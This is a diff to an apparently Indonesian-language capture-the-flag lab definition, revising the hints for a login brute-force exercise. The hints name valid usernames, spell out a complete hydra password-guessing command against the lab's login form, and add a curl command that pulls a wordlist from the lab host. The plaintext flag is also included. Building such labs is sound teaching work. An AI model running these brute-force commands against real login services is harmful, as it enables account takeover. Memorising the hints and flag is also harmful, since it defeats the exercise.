@@ -144,7 +144,8 @@ LABS = [
         "clues": [
             "Coba beberapa username dari wordlists/usernames.txt secara manual untuk mengamati perbedaan respons sistem.",
             "Username yang valid di sistem ini adalah 'hr.director' atau 'budi.santoso'.",
-            f"Jalankan hydra: hydra -l hr.director -P wordlists/passwords.txt {LAB_HOST} -s 8003 http-post-form \"/login:username=^USER^&password=^PASS^:Kata sandi keliru\""
+            f"Jalankan hydra dari folder root repo (folder wordlists/ berada di sana): hydra -l hr.director -P wordlists/passwords.txt {LAB_HOST} -s 8003 http-post-form \"/login:username=^USER^&password=^PASS^:Login gagal\"",
+            f"Jika wordlists/passwords.txt tidak ditemukan, unduh dulu dari target: curl -O http://{LAB_HOST}:8003/wordlists/passwords.txt, lalu jalankan hydra dengan -P passwords.txt",
         ],
         "flag_hash": hash_flag("KILAS{hydr4_cr3d_spr4y_hr_p0rt41_3e4982a7}")
     },
